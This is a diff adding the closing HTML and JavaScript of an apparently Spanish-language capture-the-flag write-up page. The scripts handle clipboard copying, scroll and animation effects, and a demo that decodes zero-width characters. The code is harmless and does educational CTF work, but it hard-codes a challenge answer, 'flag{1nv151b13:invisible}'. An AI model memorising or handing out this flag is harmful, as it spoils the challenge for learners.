+<p id="copy-status" role="status" aria-live="polite"></p></footer>
+
+<script>
+  /* ---- copy buttons ---- */
+  var copyStatus = document.getElementById('copy-status');
+  function legacyCopy(value){
+    var active = document.activeElement;
+    var field = document.createElement('textarea');
+    field.value = value;
+    field.setAttribute('readonly', '');
+    field.style.cssText = 'position:fixed;left:-9999px;top:0;opacity:0';
+    document.body.appendChild(field);
+    field.focus({preventScroll:true});
+    field.select();
+    field.setSelectionRange(0, value.length);
+    var copied = false;
+    try { copied = document.execCommand('copy'); } catch(error) {}
+    field.remove();
+    if(active && typeof active.focus === 'function') active.focus({preventScroll:true});
+    return copied;
+  }
+  async function copyText(value){
+    if(navigator.clipboard && window.isSecureContext){
+      try { await navigator.clipboard.writeText(value); return true; } catch(error) {}
+    }
+    return legacyCopy(value);
+  }
+  document.querySelectorAll('button[data-copy]').forEach(function(b){
+    var originalLabel = b.textContent;
+    var resetTimer;
+    b.addEventListener('click', async function(){
+      clearTimeout(resetTimer);
+      var value = b.getAttribute('data-copy');
+      var copied = await copyText(value);
+      var targetId = b.getAttribute('data-copy-target');
+      if(copied){
+        b.textContent = targetId ? '✓ Copiada' : '✓ copiado';
+        copyStatus.textContent = targetId === 'user-flag' ? 'Flag de usuario copiada.' : targetId === 'root-flag' ? 'Flag de root copiada.' : 'Comando copiado.';
+      } else {
+        var target = targetId && document.getElementById(targetId);
+        if(target){
+          var range = document.createRange();
+          range.selectNodeContents(target);
+          var selection = window.getSelection();
+          selection.removeAllRanges();
+          selection.addRange(range);
+        }
+        b.textContent = target ? 'Texto seleccionado' : 'No se pudo copiar';
+        copyStatus.textContent = target ? 'La flag está seleccionada. Pulsa Ctrl+C o usa la opción Copiar de tu dispositivo.' : 'Selecciona el comando y usa la opción Copiar de tu dispositivo.';
+      }
+      resetTimer = setTimeout(function(){ b.textContent = originalLabel; }, 2200);
+    });
+  });
+
+
+/* ---- scroll progress ---- */
+const prog=document.getElementById('prog');
+addEventListener('scroll',()=>{const h=document.documentElement;const s=h.scrollTop/(h.scrollHeight-h.clientHeight);prog.style.width=(s*100)+'%'},{passive:true});
+
+/* ---- reveal on scroll (stagger) ---- */
+const io=new IntersectionObserver((es)=>{es.forEach((e,i)=>{if(e.isIntersecting){setTimeout(()=>e.target.classList.add('in'),i*60);io.unobserve(e.target)}})},{threshold:.12});
+document.querySelectorAll('.reveal').forEach(el=>io.observe(el));
+
+/* ---- spotlight follows cursor ---- */
+const spot=document.getElementById('spot');
+addEventListener('pointermove',e=>{spot.style.opacity=1;spot.style.left=e.clientX+'px';spot.style.top=e.clientY+'px'});
+addEventListener('pointerleave',()=>spot.style.opacity=0);
+
+/* ---- count-up stats ---- */
+const cio=new IntersectionObserver((es)=>{es.forEach(e=>{if(e.isIntersecting){const el=e.target,t=+el.dataset.count;let n=0;const step=Math.max(1,Math.ceil(t/40));const iv=setInterval(()=>{n+=step;if(n>=t){n=t;clearInterval(iv)}el.textContent=n},28);cio.unobserve(el)}})},{threshold:.6});
+document.querySelectorAll('[data-count]').forEach(el=>cio.observe(el));
+
+/* ---- flag reveal ---- */
+document.querySelectorAll('[data-flag]').forEach(el=>el.addEventListener('click',()=>el.classList.toggle('show')));
+
+/* ---- zero-width decoder widget ---- */
+(function(){
+  const payload="flag{1nv151b13:invisible}";
+  let bin="";for(const ch of payload){bin+=ch.charCodeAt(0).toString(2).padStart(8,'0');}
+  const dots=document.getElementById('dots');
+  // render the hidden chars as faint visible dots to "show the invisible"
+  dots.innerHTML=[...bin].map(b=>`<span style="opacity:.0" class="zdot">${b==='0'?'​':'‍'}</span>`).join('');
+  const btn=document.getElementById('decodeBtn'),out=document.getElementById('zwout'),bitsEl=document.getElementById('bits');
+  let done=false;
+  btn.addEventListener('click',()=>{
+    if(done){return}
+    done=true;btn.textContent='⟳ decodificando…';
+    // reveal dots
+    document.querySelectorAll('.zdot').forEach((d,i)=>setTimeout(()=>{d.style.transition='opacity .3s';d.style.opacity=.5;d.style.color=bin[i]==='1'?'#22d3ee':'#716a85';d.textContent=bin[i]==='1'?'1':'0';},i*7));
+    bitsEl.textContent='';
+    let i=0;const total=bin.length;
+    const iv=setInterval(()=>{
+      bitsEl.textContent=bin.slice(0,i);
+      i+=6;
+      if(i>=total){
+        clearInterval(iv);bitsEl.textContent=bin;bitsEl.style.color='#7c5cde';
+        setTimeout(()=>{
+          const [u,p]=payload.replace(/^flag\{|\}$/g,'').split(':');
+          out.innerHTML=`➜ <span class="u">${u}</span> : <span class="p">${p}</span>`;
+          btn.textContent='✓ credenciales reveladas';btn.style.background='linear-gradient(90deg,#2ee6a8,#22d3ee)';
+        },300);
+      }
+    },16);
+  });
+})();
+
+/* ---- matrix rain (subtle, invisibility theme) ---- */
+(function(){
+  const cv=document.querySelector('canvas.matrix'),ctx=cv.getContext('2d');
+  let w,h,cols,drops;const glyphs="01 ‌‍​⁣01{}flaginvsble".split("");
+  function size(){w=cv.width=innerWidth;h=cv.height=innerHeight;cols=Math.floor(w/16);drops=Array(cols).fill(0).map(()=>Math.random()*-50)}
+  size();addEventListener('resize',size);
+  function draw(){ctx.fillStyle='rgba(4,3,8,.08)';ctx.fillRect(0,0,w,h);ctx.fillStyle='#a78bfa';ctx.font='14px monospace';
+    for(let i=0;i<cols;i++){const t=glyphs[Math.floor(Math.random()*glyphs.length)];ctx.fillText(t,i*16,drops[i]*16);if(drops[i]*16>h&&Math.random()>.975)drops[i]=0;drops[i]++}
+    requestAnimationFrame(draw)}
+  draw();
+})();
+</script>
+</body>
+</html>
